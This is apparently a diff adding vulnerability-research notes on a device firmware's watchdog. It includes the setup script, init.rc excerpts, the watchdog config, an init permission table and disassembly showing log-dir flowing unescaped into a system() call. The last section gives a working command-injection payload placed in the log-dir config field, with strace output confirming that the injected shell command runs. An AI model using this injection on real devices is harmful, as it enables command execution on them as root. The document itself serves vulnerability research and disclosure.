@@ -1,0 +1,276 @@
+# watchdog config-survival static evidence — 2026-12-22 (session 9)
+# target: fw 3.78.540761 image (work/fw378)
+
+## 1. initramfs/sbin/watchdog_setup.sh (full)
+#!/bin/sh
+# Watchdog-related setup. Argument is the processes to be monitored.
+#
+# Usage:
+#   watchdog_setup [proc] ...
+#
+# Note:
+#   1. proc is the basename of the program executed, for example,
+#      PE_Single_CPU, not /bin/PE_Single_CPU.
+#   2. this script must run after the launch of  processes that need to be
+#      monitored.
+
+WATCHDOG_DIR_IN=/etc
+CONFIG_FILE_IN=${WATCHDOG_DIR_IN}/watchdog.conf.in
+
+WATCHDOG_DIR=/data/watchdog
+
+# (b/152142674) use /data if
+# 1. /data/ is writable
+# 2. at least 1% space left
+DATA_WATCHDOG_CONF=/data/watchdog.conf.1
+cat ${CONFIG_FILE_IN} > ${DATA_WATCHDOG_CONF}
+if test $? != 0; then
+  WATCHDOG_DIR=/tmp/watchdog
+elif df /data | grep 100%; then
+  WATCHDOG_DIR=/tmp/watchdog
+fi
+rm -f ${DATA_WATCHDOG_CONF}
+
+PID_FILES_DIR=${WATCHDOG_DIR}/pid_files
+LOG_DIR=${WATCHDOG_DIR}/log
+CONFIG_FILE=${WATCHDOG_DIR}/watchdog.conf
+
+umask 077
+rm -r ${PID_FILES_DIR}
+mkdir -p ${WATCHDOG_DIR}
+chown root:chrome ${WATCHDOG_DIR}
+chmod 750 ${WATCHDOG_DIR}
+mkdir -p ${LOG_DIR}
+chown root:chrome ${LOG_DIR}
+chmod 770 ${LOG_DIR}
+mkdir -p ${PID_FILES_DIR}
+
+cat ${CONFIG_FILE_IN} > ${CONFIG_FILE}
+echo -n "created ${CONFIG_FILE}" > /dev/kmsg
+
+# default configure file uses /data/ for logs
+if echo ${WATCHDOG_DIR} | grep tmp; then
+  sed -i "s/data/tmp/" ${CONFIG_FILE}
+fi
+
+# traverse /proc/*/, find the processes to be monitored
+# and append to configure file
+cd /proc/
+for i in `ls -d [0-9]*` ; do
+  # loop over processes to be monitored
+  for monitored in $@; do
+    # exclude
+    #   - logwrapper
+    #   - self (this script)
+    if cat $i/cmdline 2>/dev/null | grep -v $0 | grep -v logwrapper |\
+        grep -w ${monitored} > /dev/null 2>&1; then
+      # output to .pidfile and .conf file
+      echo $i > ${PID_FILES_DIR}/${monitored}.pid
+      echo pidfile = ${PID_FILES_DIR}/${monitored}.pid >> ${CONFIG_FILE}
+    else
+      # not match
+    fi
+  done
+done
+
+for monitored in $@; do
+  if exists ${PID_FILES_DIR}/${monitored}.pid; then
+  else
+    # output an invalid PID, PID_MAX_LIMIT = 2^22 even for 64-bit system
+    # this will automatically force watchdog to trigger reboot
+    echo 4194304 > ${PID_FILES_DIR}/${monitored}.pid
+    echo pidfile = ${PID_FILES_DIR}/${monitored}.pid >> ${CONFIG_FILE}
+    # log the failure
+    log -t watchdog_setup.sh  "Failed to setup monitor for $monitored"
+  fi
+done
+
+## 2. init.rc: watchdog service block + boot ordering (lines 371-406, 585-590)
+    start cast_receiver
+    start ml_framework
+
+    start firewall_manager
+
+    start sntpd
+
+    # script to mount LHP
+    exec /bin/logwrapper /bin/sh /bin/localhome.sh
+
+    # allow content_shell to run freely
+    exec /bin/sleep 8
+
+    start input_service
+
+    start i2c_watchdog
+
+    #============= non-critical ==============
+
+    # TODO(ghines): Workaround to improve wifi stability with TZ
+    write /sys/class/net/mlan0/queues/rx-0/rps_cpus "3"
+    write /sys/class/net/mlan0/queues/rx-1/rps_cpus "3"
+    write /sys/class/net/mlan0/queues/rx-2/rps_cpus "3"
+    write /sys/class/net/mlan0/queues/rx-3/rps_cpus "3"
+
+    start sysmond
+
+    start console
+
+    start adbd
+    start sshd
+
+    # watchdog setup should be after launch of ampservice
+    # this is expensive since it scans procfs
+    exec /bin/sh /sbin/watchdog_setup.sh ampservice
+    start watchdog
+---
+service watchdog /bin/watchdog -F
+    socket watchdog seqpacket 0660 root watchdog
+    class service
+    oneshot
+    disabled
+
+
+## 3. squashfs-root/etc/watchdog.conf.in (full)
+#ping			= 172.31.14.1
+#ping			= 172.26.1.255
+#interface		= eth0
+#file			= /var/log/messages
+#change			= 1407
+
+# Uncomment to enable test. Setting one of these values to '0' disables it.
+# These values will hopefully never reboot your machine during normal use
+# (if your machine is really hung, the loadavg will go much higher than 25)
+#max-load-1		= 24
+#max-load-5		= 18
+#max-load-15		= 12
+
+# Note that this is the number of pages!
+# To get the real size, check how large the pagesize is on your machine.
+#min-memory		= 1
+
+#repair-binary		= /usr/sbin/repair
+#repair-timeout		=
+test-binary		= /bin/health_check
+test-timeout		= 9
+
+watchdog-device	= /dev/watchdog
+
+# Defaults compiled into the binary
+#temperature-device	=
+#max-temperature	= 120
+
+# Defaults compiled into the binary
+#admin			= root
+interval		= 10
+#logtick                = 1
+log-dir		= /data/watchdog/log
+
+# This greatly decreases the chance that watchdog won't be scheduled before
+# your machine is really loaded
+realtime		= yes
+priority		= 1
+
+# Check if syslogd is still running by enabling the following line
+#pidfile		= /var/run/syslogd.pid
+
+# set watchdog timeout to 30
+watchdog-timeout = 30
+
+## 4. init ctl_perms table (no watchdog entry)
+# init ctl_perms table @ VA 0x2efd8 (stride 12: {name_ptr,uid,gid}, NULL-terminated)
+# semantics (check_perms ctl branch @0x9834): property name starts with 'ctl.' (word 0x2e6c7463);
+#   value = service name; strcmp(value, entry.name)==0 && (entry.uid==caller_uid || (caller_gid && entry.gid==caller_gid))
+#   -> call 0x755c(cmd=name+4, service=value); else log 'Unable to %s service ctl [%s] uid:%d gid:%d pid:%d'
+idx       va name                            uid    gid
+  0 0x02efd8 mesh_supplicant                1025   1025
+  1 0x02efe4 mesh_hostapd                   1025   1025
+  2 0x02eff0 mesh_bsta                      1025   1025
+  3 0x02effc ap-api-server                  1025   1025
+  4 0x02f008 ap-av                          1025   1025
+  5 0x02f014 ap-backhaul-mgr                1025   1025
+  6 0x02f020 ap-coex                        1025   1025
+  7 0x02f02c ap-controller                  1025   1025
+  8 0x02f038 gdisp                          1025   1025
+  9 0x02f044 ap-csi-collector               1025   1025
+ 10 0x02f050 ap-csi-inference               1025   1025
+ 11 0x02f05c ap-csi-preproc                 1025   1025
+ 12 0x02f068 ap-diagnostics                 1025   1025
+ 13 0x02f074 ap-group-manager               1025   1025
+ 14 0x02f080 ap-group-monitor               1025   1025
+ 15 0x02f08c ap-hal                         1025   1025
+ 16 0x02f098 ap-optimizer                   1025   1025
+ 17 0x02f0a4 ap-metrics                     1025   1025
+ 18 0x02f0b0 ap-monitor                     1025   1025
+ 19 0x02f0bc ap-monlog                      1025   1025
+ 20 0x02f0c8 ap-pal                         1025   1025
+ 21 0x02f0d4 ap-proc-mgr                    1025   1025
+ 22 0x02f0e0 ap-rodizio                     1025   1025
+ 23 0x02f0ec ap-update-mgr                  1025   1025
+ 24 0x02f0f8 ap-vorlon-client               1025   1025
+ 25 0x02f104 ap-wifiblaster                 1025   1025
+ 26 0x02f110 ap-taxonomy                    1025   1025
+ 27 0x02f11c speed-test                     1025   1025
+ 28 0x02f128 gwifi_restart                  1025   1025
+ 29 0x02f134 gwifi_manager                  1025   1025
+ 30 0x02f140 gwifi_stop                     1025   1025
+ 31 0x02f14c webservd                       1025   1025
+ 32 0x02f158 gwifi_guest_on                 1025   1025
+ 33 0x02f164 gwifi_guest_off                1025   1025
+ 34 0x02f170 guest_restart                  1025   1025
+ 35 0x02f17c bluetoothtbd                   1002   1002
+ 36 0x02f188 cpu_bench                      1000   1000
+ 37 0x02f194 mem_bench                      1000   1000
+ 38 0x02f1a0 ml_bench                       1000   1000
+# entries=39; NULL terminator at 0x2f1ac
+# 'watchdog' present: False
+
+## 5. watchdog binary: config read order and single read at startup (main @0x7f74)
+# fopen order (objdump):
+    8180:	f8da 4000 	ldr.w	r4, [sl]
+    8184:	484f      	ldr	r0, [pc, #316]	@ (82c4 <canonicalize@@Base+0xfb4>)
+    8186:	4950      	ldr	r1, [pc, #320]	@ (82c8 <canonicalize@@Base+0xfb8>)
+    8188:	4478      	add	r0, pc
+    818a:	4479      	add	r1, pc
+    818c:	f002 ed48 	blx	ac20 <canonicalize@@Base+0x3910>
+    8190:	b9f8      	cbnz	r0, 81d2 <canonicalize@@Base+0xec2>
+    8192:	494e      	ldr	r1, [pc, #312]	@ (82cc <canonicalize@@Base+0xfbc>)
+    8194:	4658      	mov	r0, fp
+    8196:	465d      	mov	r5, fp
+    8198:	4479      	add	r1, pc
+    819a:	f002 ed42 	blx	ac20 <canonicalize@@Base+0x3910>
+    819e:	f10d 0e18 	add.w	lr, sp, #24
+    81a2:	4606      	mov	r6, r0
+    81a4:	f50e 578c 	add.w	r7, lr, #4480	@ 0x1180
+# main loop (0x9884..0x9b2a) contains no fopen; config is read once in main.
+# config parser @0x8338..0x8de0: __getdelim(line,'\n') @0x835e; leading ws skipped; '#' comment;
+#   trailing whitespace (incl newline) trimmed @0x8390-0x83a4; key match via strncmp;
+#   key helper @0x9e4c skips ws, '=', ws; value strdup'd verbatim (log-dir handler @0x8d64 -> 0x8b50 store).
+
+## 6. dumpstate -> system() command construction (@0xa094)
+# format literal @0x3276: '/chrome/dumpstate -z -w watchdog -o %s/%s'
+# args: logdir global, 'dumpstate.log' (@0x2674); system() call @0xa15e (PLT 0xb130)
+# command = /chrome/dumpstate -z -w watchdog -o <log-dir>/dumpstate.log
+
+## 7. trigger path: failed check -> repair runner -> dumpstate
+# main loop calls each check and passes its return value as r0 to 0x9c04 (repair runner):
+#   test-binary check 0x78d4 (called @0x9a32/0x9a66); pidfile check 0x676c (@0x9980); etc.
+# 0x9c04: if r1 (repair-binary path) == 0 -> 0x9dc8 -> 0x6a9c -> bl 0xa094 (dumpstate) -> system() -> reboot
+# 0x78d4 runs test-binary via fork/execl; nonzero exit -> nonzero return -> dumpstate.
+# 0x676c reads pidfile, kill(pid,0); ESRCH -> returns 3 -> dumpstate.
+
+## 8. qemu-arm-static validation of payload config (host, same binary)
+# config:
+log-dir = /tmp/x;cd tmp;cd wdtest2;id>root_id;
+interval = 1
+test-binary = /bin/false
+test-timeout = 5
+# strace (qemu-arm-static -strace):
+353780 mkdir("/tmp/x;cd tmp;cd wdtest2;id>root_id;",0750) = -1 errno=17 (File exists)
+353780 chdir("/") = 0
+353782 execve("/bin/false",{"/bin/false",NULL}) = 0
+353780 wait4(353782,0x407ff198,1,(nil)) = 353782
+353788 rt_sigaction(wait4(353788,0x407fac0c,0,(nil))SIGILL,NULL,0x4082fe08) = 0
+353788 execve("/bin/sh",{"sh","-c","/chrome/dumpstate -z -w watchdog -o /tmp/x;cd tmp;cd wdtest2;id>root_id;/dumpstate.log",NULL})sh: 1: /chrome/dumpstate: not found
+# result: shell command executed = /chrome/dumpstate -z -w watchdog -o /tmp/x;cd tmp;cd wdtest2;id>root_id;/dumpstate.log
+# root_id written by the shell:
+uid=1001(ubuntu) gid=1001(ubuntu) groups=1001(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),101(lxd),989(docker)
